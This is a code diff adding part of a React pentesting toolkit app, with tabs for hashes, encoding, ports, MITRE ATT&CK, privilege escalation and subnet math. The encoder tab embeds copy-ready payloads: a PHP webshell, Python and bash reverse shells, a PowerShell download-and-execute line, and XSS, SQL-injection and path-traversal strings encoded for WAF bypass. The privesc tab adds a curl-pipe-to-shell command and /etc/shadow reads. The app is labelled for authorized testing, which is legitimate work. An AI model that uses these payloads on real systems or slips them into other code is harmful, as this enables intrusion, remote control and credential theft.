+                    <div className="mono-out" onClick={()=>copy(`john ${m.john} --wordlist=rockyou.txt hash.txt`)}>{`john ${m.john} --wordlist=rockyou.txt hash.txt`}</div>
+                  </div>
+                ))
+              }
+            </div>
+          )}
+        </div>
+        <div>
+          <div className="card">
+            <div className="card-hd">⚙️ Hash & Encode Generator</div>
+            <div className="lbl">INPUT TEXT</div>
+            <textarea className="inp ta" style={{marginBottom:10}} placeholder="Enter text to generate all hashes and encodings..." value={genTxt} onChange={e=>setGenTxt(e.target.value)}/>
+            <button className="btn ba" style={{width:"100%"}} onClick={genHashes}>⚡ GENERATE ALL HASHES</button>
+          </div>
+          {genRes&&(
+            <div className="card">
+              <div className="card-hd">📋 Results (click any to copy)</div>
+              {Object.entries(genRes).map(([k,v])=>(
+                <div key={k} style={{marginBottom:10}}>
+                  <div className="lbl">{k.toUpperCase()}</div>
+                  <div className="mono-out" onClick={()=>copy(v)} title="Click to copy" style={{fontSize:"11px",wordBreak:"break-all"}}>{v}</div>
+                </div>
+              ))}
+            </div>
+          )}
+          <div className="card">
+            <div className="card-hd">📚 Hashcat Mode Reference</div>
+            <div style={{overflowX:"auto"}}>
+              <table className="tbl">
+                <thead><tr><th>Hash Type</th><th>Mode (-m)</th><th>Chars</th></tr></thead>
+                <tbody>
+                  {[["MD5","0","32"],["NTLM","1000","32"],["NTLMv2","5600","var"],["LM","3000","32"],["SHA-1","100","40"],["SHA-256","1400","64"],["SHA-512","1700","128"],["bcrypt","3200","60"],["SHA-512crypt","1800","var"],["Kerberoast","13100","var"],["AS-REP Roast","18200","var"],["WPA2","22000","var"],["MySQL5","300","41"],["mssql05","132","var"]].map(([h,m,c])=>(
+                    <tr key={h}>
+                      <td style={{color:"var(--accent)",fontWeight:600}}>{h}</td>
+                      <td className="tc" onClick={()=>copy(m)}>-m {m}</td>
+                      <td style={{color:"var(--text3)"}}>{c}</td>
+                    </tr>
+                  ))}
+                </tbody>
+              </table>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+  );
+}
+/* ══════════════════════════════════════════════════
+   TAB 2: ENCODER / DECODER
+══════════════════════════════════════════════════ */
+function EncoderPage(){
+  const[inp,setInp]=useState("");
+  const[out,setOut]=useState("");
+  const[mode,setMode]=useState("b64enc");
+  const[mInp,setMInp]=useState("");
+  const[mOut,setMOut]=useState(null);
+
+  const MODES=[
+    {v:"b64enc",l:"Base64 Encode"},{v:"b64dec",l:"Base64 Decode"},
+    {v:"urlenc",l:"URL Encode"},{v:"urldec",l:"URL Decode"},
+    {v:"url2enc",l:"Double URL Encode"},{v:"htmlenc",l:"HTML Entity Encode"},
+    {v:"htmldec",l:"HTML Entity Decode"},{v:"htmlnum",l:"HTML Numeric Entities"},
+    {v:"hexenc",l:"Text → Hex (\\x)"},{v:"hexspaced",l:"Text → Hex (spaced)"},
+    {v:"hexdec",l:"Hex → Text"},{v:"b64url",l:"Base64 URL (JWT safe)"},
+    {v:"unicode",l:"Unicode Escape (\\u)"},{v:"rot13",l:"ROT13"},
+    {v:"rev",l:"Reverse String"},{v:"binenc",l:"Text → Binary"},
+    {v:"bindec",l:"Binary → Text"},
+  ];
+
+  const MORSE={"A":".-","B":"-...","C":"-.-.","D":"-..","E":".","F":"..-.","G":"--.","H":"....","I":"..","J":".---","K":"-.-","L":".-..","M":"--","N":"-.","O":"---","P":".--.","Q":"--.-","R":".-.","S":"...","T":"-","U":"..-","V":"...-","W":".--","X":"-..-","Y":"-.--","Z":"--..","0":"-----","1":".----","2":"..---","3":"...--","4":"....-","5":".....","6":"-....","7":"--...","8":"---..","9":"----.",".":" .-.-.-",",":" --..--"," ":"/"};
+
+  const process=()=>{
+    try{
+      let r="";
+      switch(mode){
+        case"b64enc":r=btoa(unescape(encodeURIComponent(inp)));break;
+        case"b64dec":r=decodeURIComponent(escape(atob(inp)));break;
+        case"urlenc":r=encodeURIComponent(inp);break;
+        case"urldec":r=decodeURIComponent(inp);break;
+        case"url2enc":r=encodeURIComponent(encodeURIComponent(inp));break;
+        case"htmlenc":r=inp.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;").replace(/"/g,"&quot;").replace(/'/g,"&#39;");break;
+        case"htmldec":r=inp.replace(/&amp;/g,"&").replace(/&lt;/g,"<").replace(/&gt;/g,">").replace(/&quot;/g,'"').replace(/&#39;/g,"'").replace(/&#(\d+);/g,(_,n)=>String.fromCharCode(Number(n)));break;
+        case"htmlnum":r=Array.from(inp).map(c=>`&#${c.charCodeAt(0)};`).join("");break;
+        case"hexenc":r=Array.from(new TextEncoder().encode(inp)).map(b=>`\\x${b.toString(16).padStart(2,"0")}`).join("");break;
+        case"hexspaced":r=Array.from(new TextEncoder().encode(inp)).map(b=>b.toString(16).padStart(2,"0")).join(" ");break;
+        case"hexdec":r=new TextDecoder().decode(new Uint8Array(inp.trim().split(/\s+/).map(b=>parseInt(b,16))));break;
+        case"b64url":r=btoa(unescape(encodeURIComponent(inp))).replace(/\+/g,"-").replace(/\//g,"_").replace(/=/g,"");break;
+        case"unicode":r=Array.from(inp).map(c=>`\\u${c.charCodeAt(0).toString(16).padStart(4,"0")}`).join("");break;
+        case"rot13":r=inp.replace(/[a-zA-Z]/g,c=>{const b=c<='Z'?65:97;return String.fromCharCode(((c.charCodeAt(0)-b+13)%26)+b);});break;
+        case"rev":r=Array.from(inp).reverse().join("");break;
+        case"binenc":r=Array.from(new TextEncoder().encode(inp)).map(b=>b.toString(2).padStart(8,"0")).join(" ");break;
+        case"bindec":r=new TextDecoder().decode(new Uint8Array(inp.trim().split(/\s+/).map(b=>parseInt(b,2))));break;
+        default:r="Unknown mode";
+      }
+      setOut(r);
+    }catch(e){setOut("Error: "+e.message);}
+  };
+
+  const genAll=()=>{
+    if(!mInp.trim()){window.__toast("Enter text first","e");return;}
+    const t=mInp;
+    setMOut({
+      "Base64":btoa(unescape(encodeURIComponent(t))),
+      "URL Encode":encodeURIComponent(t),
+      "Double URL":encodeURIComponent(encodeURIComponent(t)),
+      "HTML Entities":t.replace(/&/g,"&amp;").replace(/</g,"&lt;").replace(/>/g,"&gt;").replace(/"/g,"&quot;"),
+      "HTML Numeric":Array.from(t).map(c=>`&#${c.charCodeAt(0)};`).join(""),
+      "Hex (\\x)":Array.from(new TextEncoder().encode(t)).map(b=>`\\x${b.toString(16).padStart(2,"0")}`).join(""),
+      "Hex (spaced)":Array.from(new TextEncoder().encode(t)).map(b=>b.toString(16).padStart(2,"0")).join(" "),
+      "Unicode (\\u)":Array.from(t).map(c=>`\\u${c.charCodeAt(0).toString(16).padStart(4,"0")}`).join(""),
+      "Base64 URL":btoa(unescape(encodeURIComponent(t))).replace(/\+/g,"-").replace(/\//g,"_").replace(/=/g,""),
+      "ROT13":t.replace(/[a-zA-Z]/g,c=>{const b=c<='Z'?65:97;return String.fromCharCode(((c.charCodeAt(0)-b+13)%26)+b);}),
+      "Reverse":Array.from(t).reverse().join(""),
+      "Morse":Array.from(t.toUpperCase()).map(c=>MORSE[c]||"?").join(" "),
+    });
+  };
+
+  return(
+    <div className="pg">
+      <div className="pg-title">🔄 ENCODER / DECODER</div>
+      <div className="pg-sub">17 encoding/decoding modes. Multi-encode generator for WAF bypass payload crafting. Essential for XSS bypasses, SQL injection, CTF challenges, and security testing.</div>
+      <div className="g2">
+        <div>
+          <div className="card">
+            <div className="card-hd">🔄 Single Mode Converter</div>
+            <div className="lbl">MODE</div>
+            <select className="sel" style={{marginBottom:10}} value={mode} onChange={e=>setMode(e.target.value)}>
+              {MODES.map(m=><option key={m.v} value={m.v}>{m.l}</option>)}
+            </select>
+            <div className="lbl">INPUT</div>
+            <textarea className="inp ta" style={{marginBottom:10}} placeholder="Paste input..." value={inp} onChange={e=>setInp(e.target.value)}/>
+            <button className="btn ba" style={{width:"100%",marginBottom:8}} onClick={process}>⚡ CONVERT</button>
+            {out&&(
+              <>
+                <div className="lbl">OUTPUT</div>
+                <div className="out-box" style={{cursor:"pointer"}} onClick={()=>copy(out)} title="Click to copy">{out}</div>
+                <button className="btn bg sm" style={{marginTop:6}} onClick={()=>copy(out)}>📋 Copy</button>
+              </>
+            )}
+          </div>
+          <div className="card">
+            <div className="card-hd">🛡️ WAF Bypass Encodings</div>
+            {[
+              {type:"XSS",orig:"<script>alert(1)</script>",enc:"%3Cscript%3Ealert%281%29%3C%2Fscript%3E",method:"URL"},
+              {type:"XSS",orig:"<img onerror=alert(1)>",enc:"&#60;img onerror&#61;alert&#40;1&#41;&#62;",method:"HTML Entities"},
+              {type:"XSS",orig:"<svg onload=alert(1)>",enc:"\\u003csvg onload\\u003dalert(1)\\u003e",method:"Unicode"},
+              {type:"SQLi",orig:"' OR 1=1--",enc:"%27+OR+1%3D1--",method:"URL (+space)"},
+              {type:"SQLi",orig:"UNION SELECT",enc:"UNiOn%20SeLECt",method:"Mixed case + URL"},
+              {type:"SQLi",orig:"OR",enc:"||",method:"SQL alternate"},
+              {type:"LFI",orig:"../etc/passwd",enc:"..%2Fetc%2Fpasswd",method:"URL"},
+              {type:"LFI",orig:"../etc/passwd",enc:"....//etc//passwd",method:"Double slash"},
+            ].map((b,i)=>(
+              <div key={i} style={{background:"rgba(0,0,0,.18)",border:"1px solid var(--border)",borderRadius:"6px",padding:"10px 12px",marginBottom:"6px"}}>
+                <div style={{display:"flex",gap:"5px",marginBottom:"5px"}}>
+                  <span style={{fontSize:"9px",padding:"2px 7px",borderRadius:"8px",background:"rgba(255,170,0,.1)",color:"#ffaa00",border:"1px solid rgba(255,170,0,.25)"}}>{b.type}</span>
+                  <span style={{fontSize:"9px",padding:"2px 7px",borderRadius:"8px",background:"rgba(0,255,136,.07)",color:"var(--accent)",border:"1px solid var(--border)"}}>{b.method}</span>
+                </div>
+                <div style={{fontSize:"10px",color:"var(--text3)",marginBottom:"3px"}}>Original: <span style={{color:"var(--text2)"}}>{b.orig}</span></div>
+                <div className="mono-out" style={{fontSize:"10.5px"}} onClick={()=>copy(b.enc)}>{b.enc}</div>
+              </div>
+            ))}
+          </div>
+        </div>
+        <div>
+          <div className="card">
+            <div className="card-hd">⚡ Multi-Encode Generator</div>
+            <div className="lbl">INPUT PAYLOAD</div>
+            <textarea className="inp ta" style={{marginBottom:10}} placeholder="e.g. <script>alert(1)</script> or ' OR 1=1--" value={mInp} onChange={e=>setMInp(e.target.value)}/>
+            <button className="btn ba" style={{width:"100%"}} onClick={genAll}>⚡ GENERATE ALL ENCODINGS</button>
+          </div>
+          {mOut&&(
+            <div className="card">
+              <div className="card-hd">📋 All Encodings</div>
+              {Object.entries(mOut).map(([k,v])=>(
+                <div key={k} style={{marginBottom:9}}>
+                  <div className="lbl">{k.toUpperCase()}</div>
+                  <div className="mono-out" style={{fontSize:"10.5px",wordBreak:"break-all"}} onClick={()=>copy(v)} title="Click to copy">{v}</div>
+                </div>
+              ))}
+            </div>
+          )}
+          <div className="card">
+            <div className="card-hd">📚 Common Security Payloads (Base64)</div>
+            {[
+              {n:"PHP Webshell",b64:"PD9waHAgaWYoaXNzZXQoJF9SRVFVRVNUWydjbWQnXSkpe2VjaG8gc3lzdGVtKCRfUkVRVUVTVFsnY21kJ10pO30/Pg==",d:"<?php if(isset($_REQUEST['cmd'])){echo system($_REQUEST['cmd']);}?>"},
+              {n:"Python3 Reverse Shell",b64:"aW1wb3J0IHNvY2tldCxzdWJwcm9jZXNzLG9zO3M9c29ja2V0LnNvY2tldCgpO3MuY29ubmVjdCgoJ0lQJyw0NDQ0KSk7b3MuZHVwMihzLmZpbGVubygpLDApO29zLmR1cDIocy5maWxlbm8oKSwxKTtvcy5kdXAyKHMuZmlsZW5vKCksMik7c3VicHJvY2Vzcy5jYWxsKFsnL2Jpbi9zaCddKQ==",d:"python3 socket reverse shell"},
+              {n:"Bash Reverse Shell",b64:"YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4wLjAuMS80NDQ0IDA+JjE=",d:"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"},
+              {n:"PowerShell Download+Exec",b64:"SUVYKChuZXctb2JqZWN0IG5ldC53ZWJjbGllbnQpLmRvd25sb2Fkc3RyaW5nKCdodHRwOi8vSVAvcy5wczEnKSk=",d:"IEX((new-object net.webclient).downloadstring('http://IP/s.ps1'))"},
+              {n:"XSS Alert",b64:"PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==",d:"<script>alert(1)</script>"},
+            ].map((item,i)=>(
+              <div key={i} style={{padding:"8px 0",borderBottom:"1px solid rgba(255,255,255,.04)"}}>
+                <div style={{fontSize:"12px",color:"var(--text)",fontWeight:600,marginBottom:"2px"}}>{item.n}</div>
+                <div style={{fontSize:"10px",color:"var(--text3)",marginBottom:"4px"}}>{item.d}</div>
+                <div className="mono-out" style={{fontSize:"10px"}} onClick={()=>copy(item.b64)}>{item.b64.substring(0,55)}...</div>
+              </div>
+            ))}
+          </div>
+        </div>
+      </div>
+    </div>
+  );
+}
+/* ══════════════════════════════════════════════════
+   TAB 3: PORT REFERENCE
+══════════════════════════════════════════════════ */
+function PortPage(){
+  const[search,setSearch]=useState("");
+  const[risk,setRisk]=useState("All");
+  const[sel,setSel]=useState(null);
+  const filtered=useMemo(()=>{
+    let p=[...PORTS];
+    if(risk!=="All")p=p.filter(x=>x.risk===risk);
+    if(search.trim()){const q=search.toLowerCase();p=p.filter(x=>String(x.n).includes(q)||x.svc.toLowerCase().includes(q)||x.desc.toLowerCase().includes(q)||x.atk.toLowerCase().includes(q));}
+    return p;
+  },[search,risk]);
+  const riskC={high:"#ff4444",med:"#ffaa00",low:"#00c864"};
+  const cnt={All:PORTS.length,high:PORTS.filter(x=>x.risk==="high").length,med:PORTS.filter(x=>x.risk==="med").length,low:PORTS.filter(x=>x.risk==="low").length};
+  return(
+    <div className="pg">
+      <div className="pg-title">📡 PORT REFERENCE</div>
+      <div className="pg-sub">{PORTS.length} ports with attack vectors, exploitation techniques, and nmap scan commands. Click any port for full details.</div>
+      <div className="stat-row">
+        {[["Total",PORTS.length,"var(--accent)"],["High Risk",cnt.high,"#ff4444"],["Medium",cnt.med,"#ffaa00"],["Low",cnt.low,"#00c864"]].map(([l,v,c])=>(
+          <div key={l} className="stat"><div className="sv" style={{color:c}}>{v}</div><div className="sl">{l.toUpperCase()}</div></div>
+        ))}
+      </div>
+      <div style={{display:"flex",gap:10,marginBottom:14,flexWrap:"wrap"}}>
+        <input className="sbox" style={{maxWidth:280}} placeholder="🔍 Port, service, attack..." value={search} onChange={e=>setSearch(e.target.value)}/>
+        <div className="pills" style={{margin:0}}>
+          {["All","high","med","low"].map(r=>(
+            <button key={r} className={`pill ${risk===r?"on":""}`} onClick={()=>setRisk(r)}>
+              {r==="All"?`All (${cnt.All})`:r==="high"?`High (${cnt.high})`:r==="med"?`Medium (${cnt.med})`:`Low (${cnt.low})`}
+            </button>
+          ))}
+        </div>
+      </div>
+      <div className="g4">
+        {filtered.map(p=>(
+          <div key={p.n} className="port-card" onClick={()=>setSel(p)}>
+            <div style={{fontFamily:"'Rajdhani',sans-serif",fontSize:"20px",fontWeight:700,color:"var(--accent)"}}>{p.n}</div>
+            <div style={{fontSize:"13px",color:"var(--text)",fontWeight:600,marginTop:2}}>{p.svc}</div>
+            <div style={{fontSize:"10px",color:"var(--text3)",marginTop:2}}>{p.proto}</div>
+            <div style={{fontSize:"9px",padding:"2px 8px",borderRadius:"8px",display:"inline-block",marginTop:6,fontWeight:600,border:"1px solid",
+              ...(p.risk==="high"?{background:"rgba(255,60,60,.1)",color:"#ff4444",borderColor:"rgba(255,60,60,.3)"}:p.risk==="med"?{background:"rgba(255,170,0,.1)",color:"#ffaa00",borderColor:"rgba(255,170,0,.3)"}:{background:"rgba(0,200,100,.1)",color:"#00c864",borderColor:"rgba(0,200,100,.3)"})}}>
+              {p.risk==="high"?"⚠ HIGH":p.risk==="med"?"⚡ MED":"✅ LOW"}
+            </div>
+            <div style={{fontSize:"11px",color:"var(--text3)",marginTop:7,lineHeight:1.5}}>{p.desc.substring(0,80)}{p.desc.length>80?"...":""}</div>
+          </div>
+        ))}
+      </div>
+      {sel&&(
+        <Modal title={`Port ${sel.n} — ${sel.svc}`} onClose={()=>setSel(null)}
+          footer={<><button className="btn ba sm" onClick={()=>copy(`nmap -sV -sC -p ${sel.n} <target>`)}>📋 Copy Nmap</button><button className="btn bg sm" onClick={()=>setSel(null)}>Close</button></>}>
+          <div style={{display:"flex",gap:8,marginBottom:14}}>
+            <span style={{fontSize:"11px",padding:"3px 10px",borderRadius:"12px",fontWeight:600,border:"1px solid",
+              ...(sel.risk==="high"?{background:"rgba(255,60,60,.1)",color:"#ff4444",borderColor:"rgba(255,60,60,.3)"}:sel.risk==="med"?{background:"rgba(255,170,0,.1)",color:"#ffaa00",borderColor:"rgba(255,170,0,.3)"}:{background:"rgba(0,200,100,.1)",color:"#00c864",borderColor:"rgba(0,200,100,.3)"})}}>
+              {sel.risk==="high"?"⚠ HIGH RISK":sel.risk==="med"?"⚡ MEDIUM RISK":"✅ LOW RISK"}
+            </span>
+            <span style={{fontSize:"11px",padding:"3px 10px",borderRadius:"12px",background:"rgba(0,255,136,.07)",color:"var(--accent)",border:"1px solid var(--border)"}}>{sel.proto}</span>
+          </div>
+          <p style={{fontSize:"13px",color:"var(--text2)",lineHeight:1.7,marginBottom:14}}>{sel.desc}</p>
+          <div className="lbl">ATTACK VECTORS</div>
+          <p style={{fontSize:"12px",color:"#ff8c00",lineHeight:1.7,marginBottom:14}}>{sel.atk}</p>
+          <div className="lbl">NMAP COMMANDS</div>
+          {[`nmap -sV -p ${sel.n} <target>`,`nmap -sV -sC -p ${sel.n} <target>`,`nmap --script=default,vuln -p ${sel.n} <target>`,sel.proto.includes("UDP")?`nmap -sU -p ${sel.n} <target>`:null].filter(Boolean).map((cmd,i)=>(
+            <div key={i} className="mono-out" style={{fontSize:"11.5px"}} onClick={()=>copy(cmd)}>{cmd}</div>
+          ))}
+        </Modal>
+      )}
+    </div>
+  );
+}
+
+/* ══════════════════════════════════════════════════
+   TAB 4: MITRE ATT&CK BROWSER
+══════════════════════════════════════════════════ */
+function MitrePage(){
+  const[search,setSearch]=useState("");
+  const[openT,setOpenT]=useState({});
+  const[selTech,setSelTech]=useState(null);
+  const toggle=id=>setOpenT(p=>({...p,[id]:!p[id]}));
+  const filtered=useMemo(()=>{
+    if(!search.trim())return MITRE;
+    const q=search.toLowerCase();
+    return MITRE.map(t=>({...t,techniques:t.techniques.filter(x=>x.id.toLowerCase().includes(q)||x.name.toLowerCase().includes(q)||x.desc.toLowerCase().includes(q)||x.tools?.some(tl=>tl.toLowerCase().includes(q)))})).filter(t=>t.techniques.length>0||t.name.toLowerCase().includes(q));
+  },[search]);
+  const total=MITRE.reduce((a,t)=>a+t.techniques.length,0);
+  return(
+    <div className="pg">
+      <div className="pg-title">🎯 MITRE ATT&CK</div>
+      <div className="pg-sub">{MITRE.length} tactics · {total} techniques mapped to real tools. The framework used by red teams, threat intel, and detection engineers worldwide.</div>
+      <div className="stat-row">
+        {[["Tactics",MITRE.length,"var(--accent)"],["Techniques",total,"#00d4ff"],["Tool Mappings",MITRE.reduce((a,t)=>a+t.techniques.reduce((b,x)=>b+(x.tools?.length||0),0),0),"#ff8c00"]].map(([l,v,c])=>(
+          <div key={l} className="stat"><div className="sv" style={{color:c}}>{v}</div><div className="sl">{l.toUpperCase()}</div></div>
+        ))}
+      </div>
+      <input className="sbox" style={{marginBottom:14}} placeholder="🔍 Search tactics, techniques, tools..." value={search} onChange={e=>setSearch(e.target.value)}/>
+      {filtered.map(tactic=>(
+        <div key={tactic.id} className="mitre-tactic" style={{"--tc":tactic.color}}>
+          <div className="tactic-hd" onClick={()=>toggle(tactic.id)}>
+            <span style={{fontSize:"10px",color:tactic.color,fontWeight:700,letterSpacing:"1px",background:"rgba(255,255,255,.06)",padding:"3px 8px",borderRadius:"5px",flexShrink:0}}>{tactic.id}</span>
+            <div style={{flex:1}}>
+              <div style={{fontFamily:"'Rajdhani',sans-serif",fontSize:"15px",fontWeight:700,color:"var(--text)",letterSpacing:".5px"}}>{tactic.name}</div>
+              <div style={{fontSize:"10px",color:"var(--text3)",marginTop:"1px"}}>{tactic.desc} · {tactic.techniques.length} techniques</div>
+            </div>
+            <span style={{color:"var(--text3)",fontSize:"16px",transition:"transform .25s",transform:openT[tactic.id]?"rotate(180deg)":"none",flexShrink:0}}>▾</span>
+          </div>
+          {openT[tactic.id]&&(
+            <div style={{borderTop:"1px solid var(--border)"}}>
+              {tactic.techniques.map(tech=>(
+                <div key={tech.id} className="tech-row" onClick={()=>setSelTech({...tech,tacticColor:tactic.color})}>
+                  <span className="tech-id">{tech.id}</span>
+                  <div style={{flex:1}}>
+                    <div style={{fontSize:"12px",color:"var(--text)",fontWeight:600,marginBottom:"2px"}}>{tech.name}</div>
+                    <div style={{fontSize:"11px",color:"var(--text3)",lineHeight:1.5}}>{tech.desc}</div>
+                    {tech.tools?.length>0&&(
+                      <div style={{display:"flex",gap:4,flexWrap:"wrap",marginTop:4}}>
+                        {tech.tools.map(t=><span key={t} style={{fontSize:"9px",padding:"1px 6px",borderRadius:"5px",background:"rgba(255,255,255,.04)",border:"1px solid rgba(255,255,255,.07)",color:"var(--text3)"}}>{t}</span>)}
+                      </div>
+                    )}
+                  </div>
+                  <span style={{color:"var(--text3)",fontSize:"12px",flexShrink:0}}>›</span>
+                </div>
+              ))}
+            </div>
+          )}
+        </div>
+      ))}
+      {selTech&&(
+        <Modal title={`${selTech.id} — ${selTech.name}`} onClose={()=>setSelTech(null)}
+          footer={<><a href={`https://attack.mitre.org/techniques/${selTech.id}/`} target="_blank" rel="noreferrer" className="btn ba sm" style={{textDecoration:"none"}}>🌐 ATT&CK Page</a><button className="btn bg sm" onClick={()=>setSelTech(null)}>Close</button></>}>
+          <p style={{fontSize:"13px",color:"var(--text2)",lineHeight:1.7,marginBottom:14}}>{selTech.desc}</p>
+          {selTech.tools?.length>0&&<>
+            <div className="lbl">TOOLS / TECHNIQUES</div>
+            <div style={{display:"flex",gap:6,flexWrap:"wrap",margin:"6px 0 14px"}}>
+              {selTech.tools.map(t=><span key={t} style={{fontSize:"12px",padding:"4px 11px",borderRadius:"12px",background:"rgba(0,255,136,.08)",border:"1px solid var(--border2)",color:"var(--accent)"}}>{t}</span>)}
+            </div>
+          </>}
+          <div className="lbl">REFERENCE</div>
+          <a href={`https://attack.mitre.org/techniques/${selTech.id}/`} target="_blank" rel="noreferrer" style={{color:"var(--accent)",fontSize:"12px",display:"block",marginTop:5}}>
+            https://attack.mitre.org/techniques/{selTech.id}/
+          </a>
+        </Modal>
+      )}
+    </div>
+  );
+}
+/* ══════════════════════════════════════════════════
+   TAB 5: PRIVILEGE ESCALATION GUIDE
+══════════════════════════════════════════════════ */
+function PrivescPage(){
+  const[os,setOs]=useState("linux");
+  const[open,setOpen]=useState({});
+  const toggle=k=>setOpen(p=>({...p,[k]:!p[k]}));
+  const data=PRIVESC[os];
+  return(
+    <div className="pg">
+      <div className="pg-title">⬆️ PRIVILEGE ESCALATION</div>
+      <div className="pg-sub">Comprehensive Linux and Windows privilege escalation techniques. Every check with explanation, expert tips, and copy-ready commands. For authorized pentesting only.</div>
+      <div style={{display:"grid",gridTemplateColumns:"1fr 1fr",gap:12,marginBottom:18}} className="qc-grid">
+        <div className="card" style={{borderColor:"rgba(0,255,136,.22)"}}>
+          <div style={{fontFamily:"'Rajdhani',sans-serif",fontSize:"13px",fontWeight:700,color:"var(--accent)",marginBottom:8,letterSpacing:"1px"}}>⚡ LINUX QUICK ENUM</div>
+          {["curl -L https://linpeas.sh | sh","sudo -l","find / -perm -4000 -type f 2>/dev/null","cat /etc/crontab; ls -la /etc/cron.*","getcap -r / 2>/dev/null","cat /etc/passwd; cat /etc/shadow 2>/dev/null"].map((cmd,i)=>(
+            <div key={i} className="priv-cmd" onClick={()=>copy(cmd)}>{cmd}</div>
+          ))}
+        </div>
+        <div className="card" style={{borderColor:"rgba(255,140,0,.22)"}}>
+          <div style={{fontFamily:"'Rajdhani',sans-serif",fontSize:"13px",fontWeight:700,color:"#ff8c00",marginBottom:8,letterSpacing:"1px"}}>⚡ WINDOWS QUICK ENUM</div>
+          {["winpeas.exe cmd fast","whoami /all","whoami /priv",'wmic service get name,pathname | findstr /i "c:\\" | findstr /iv "system32"',"reg query HKLM /f password /t REG_SZ /s","Get-HotFix | Sort-Object InstalledOn | Select -Last 10"].map((cmd,i)=>(
+            <div key={i} className="priv-cmd" style={{color:"#ffaa00"}} onClick={()=>copy(cmd)}>{cmd}</div>
+          ))}
+        </div>
+      </div>
+      <div style={{display:"flex",gap:8,marginBottom:18}}>
+        {[["linux","🐧 Linux / macOS"],["windows","🪟 Windows"]].map(([k,l])=>(
+          <button key={k} className={`btn sm ${os===k?"ba":"bg"}`} onClick={()=>setOs(k)}>{l}</button>
+        ))}
+      </div>
+      {data.map((section,si)=>(
+        <div key={si} className="step-card">
+          <div className="step-hd" onClick={()=>toggle(`s${si}`)}>
+            <div style={{width:32,height:32,borderRadius:8,display:"flex",alignItems:"center",justifyContent:"center",fontFamily:"'Rajdhani',sans-serif",fontSize:"15px",fontWeight:700,background:"rgba(0,255,136,.1)",color:"var(--accent)",flexShrink:0}}>{section.ico}</div>
+            <div style={{flex:1}}>
+              <div style={{fontFamily:"'Rajdhani',sans-serif",fontSize:"15px",fontWeight:700,color:"var(--text)",letterSpacing:".5px"}}>{section.cat}</div>
+              <div style={{fontSize:"10px",color:"var(--text3)",marginTop:1}}>{section.checks.length} checks</div>
+            </div>
+            <span style={{color:"var(--text3)",fontSize:"16px",transition:"transform .25s",transform:open[`s${si}`]?"rotate(180deg)":"none"}}>▾</span>
+          </div>
+          <div className={`step-body ${open[`s${si}`]?"open":""}`}>
+            <div style={{borderTop:"1px solid var(--border)"}}>
+              {section.checks.map((chk,ci)=>(
+                <div key={ci} style={{padding:"12px 16px",borderBottom:"1px solid rgba(255,255,255,.04)"}}>
+                  <div style={{fontSize:"13px",color:"var(--text)",fontWeight:600,marginBottom:5}}>{chk.name}</div>
+                  {chk.tip&&<div className="tip-box">💡 {chk.tip}</div>}
+                  {chk.cmd.split("\n").map((line,li)=>(
+                    <div key={li} className="priv-cmd" onClick={()=>copy(line)} style={{marginBottom:3}}>{line}</div>
+                  ))}
+                </div>
+              ))}
+            </div>
+          </div>
+        </div>
+      ))}
+      <style>{`@media(max-width:640px){.qc-grid{grid-template-columns:1fr!important}}`}</style>
+    </div>
+  );
+}
+
+/* ══════════════════════════════════════════════════
+   TAB 6: NETWORK CALCULATOR
+══════════════════════════════════════════════════ */
+function NetCalcPage(){
+  const[ip,setIp]=useState("192.168.1.0");
+  const[cidr,setCidr]=useState("24");
+  const[res,setRes]=useState(null);
+  const[convInp,setConvInp]=useState("");
+  const[convOut,setConvOut]=useState(null);
+
+  const ipToLong=ip=>ip.split(".").reduce((acc,oct)=>(acc<<8)+parseInt(oct),0)>>>0;
+  const longToIp=n=>`${(n>>>24)&255}.${(n>>>16)&255}.${(n>>>8)&255}.${n&255}`;
+
+  const calc=()=>{
+    try{
+      const c=parseInt(cidr);
+      if(isNaN(c)||c<0||c>32){window.__toast("CIDR must be 0-32","e");return;}
+      const parts=ip.trim().split(".");
+      if(parts.length!==4||parts.some(p=>isNaN(parseInt(p))||parseInt(p)<0||parseInt(p)>255)){window.__toast("Invalid IP address","e");return;}
+      const ipL=ipToLong(ip.trim());
+      const mask=c===0?0:(0xFFFFFFFF<<(32-c))>>>0;
+      const network=ipL&mask;
+      const broadcast=network|(~mask>>>0);
+      const hosts=c>=31?Math.max(0,broadcast-network-1):broadcast-network-1;
+      const a=network>>>24;const b=(network>>>16)&255;
+      const isPriv=a===10||(a===172&&b>=16&&b<=31)||(a===192&&b===168)||(a===169&&b===254)||(a===127);
+      setRes({network:longToIp(network),broadcast:longToIp(broadcast),
+        first:c<31?longToIp(network+1):"N/A",last:c<31?longToIp(broadcast-1):"N/A",
+        mask:longToIp(mask),cidr:c,hosts:Math.max(0,hosts).toLocaleString(),
+        total:Math.pow(2,32-c).toLocaleString(),
+        hex:"0x"+network.toString(16).toUpperCase().padStart(8,"0"),
+        bin:network.toString(2).padStart(32,"0").match(/.{8}/g).join("."),isPriv
+      });
+    }catch(e){window.__toast("Error: "+e.message,"e");}
+  };
+
+  const convertIp=()=>{
+    const t=convInp.trim();
+    try{
+      let n;
+      if(/^\d{1,3}\.\d{1,3}\.\d{1,3}\.\d{1,3}$/.test(t)){n=ipToLong(t);}
+      else if(/^0x[a-fA-F0-9]+$/.test(t)){n=parseInt(t,16)>>>0;}
+      else if(/^\d+$/.test(t)){n=parseInt(t)>>>0;}
+      else{window.__toast("Enter dotted IP, decimal integer, or 0x hex","e");return;}
+      setConvOut({dotted:longToIp(n),decimal:n.toString(),hex:"0x"+n.toString(16).toUpperCase().padStart(8,"0"),binary:n.toString(2).padStart(32,"0").match(/.{8}/g).join("."),octal:"0"+n.toString(8)});
+    }catch(e){window.__toast("Invalid input","e");}
+  };
+
+  return(
+    <div className="pg">
+      <div className="pg-title">🌐 NETWORK CALCULATOR</div>
+      <div className="pg-sub">Subnet/CIDR calculator, IP format converter (dotted/decimal/hex/binary), nmap reference, and private IP range quick reference for penetration testing and recon.</div>
+      <div className="g2">
+        <div>
+          <div className="card">
+            <div className="card-hd">📐 Subnet / CIDR Calculator</div>
+            <div style={{display:"flex",gap:10,marginBottom:10}}>
+              <div style={{flex:1}}>
+                <div className="lbl">IP ADDRESS</div>
+                <input className="inp" placeholder="192.168.1.0" value={ip} onChange={e=>setIp(e.target.value)}/>
+              </div>
+              <div style={{flex:"0 0 80px"}}>
+                <div className="lbl">CIDR</div>
